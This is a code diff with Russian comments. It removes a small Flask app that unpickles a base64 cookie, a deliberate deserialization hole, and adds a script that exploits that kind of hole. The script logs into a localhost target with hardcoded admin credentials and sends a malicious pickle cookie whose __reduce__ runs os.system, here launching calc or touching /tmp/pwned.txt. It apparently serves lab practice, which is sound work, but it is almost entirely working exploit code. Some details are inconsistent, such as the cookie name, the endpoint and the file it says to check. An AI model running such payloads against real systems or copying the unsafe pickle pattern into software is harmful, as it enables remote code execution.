@@ -1,26 +1,41 @@
 import pickle
 import base64
-from flask import Flask, request, make_response
+import os
+import requests
 
-app = Flask(__name__)
+TARGET = "http://localhost:5000"
+LOGIN = "admin"
+PASSWORD = "admin123"
 
-@app.route('/')
-def index():
-    # Читаем куку 'settings'
-    cookie_data = request.cookies.get('settings')
-    if cookie_data:
-        # Декодируем из base64 и десериализуем через pickle (ОПАСНО!)
-        raw = base64.b64decode(cookie_data)
-        user_settings = pickle.loads(raw)
-        return f"<h1>Ваши настройки:</h1><pre>{user_settings}</pre>"
-    else:
-        # Инициализируем настройки по умолчанию
-        default_settings = {'theme': 'light', 'lang': 'ru'}
-        pickled = pickle.dumps(default_settings)
-        encoded = base64.b64encode(pickled).decode()
-        resp = make_response("<h1>Настройки сохранены.</h1>")
-        resp.set_cookie('settings', encoded)
-        return resp
+session = requests.Session()
 
-if __name__ == '__main__':
-    app.run(debug=True)
+# Логинимся
+session.post(f"{TARGET}/login", data={"login": LOGIN, "password": PASSWORD})
+
+# ВНИМАНИЕ: команда зависит от ОС!
+# Для Windows:
+COMMAND = "calc"
+# Для Linux:
+# COMMAND = "touch /tmp/pwned.txt"
+
+class Exploit:
+    def __reduce__(self):
+        return (os.system, (COMMAND,))
+
+malicious_pickle = pickle.dumps(Exploit())
+malicious_cookie = base64.b64encode(malicious_pickle).decode()
+
+# Сначала создадим папку C:\temp на Windows (если нет)
+if os.name == 'nt':
+    os.makedirs("C:\\temp", exist_ok=True)
+
+session.cookies.set("theme_settings", malicious_cookie)
+resp = session.get(f"{TARGET}/get-theme")
+
+print(f"Статус: {resp.status_code}")
+print(f"Ответ сервера: {resp.text[:200]}")
+print(f"\nПроверь файл:")
+if os.name == 'nt':
+    print("  C:\\temp\\pwned.txt")
+else:
+    print("  /tmp/pwned.txt")
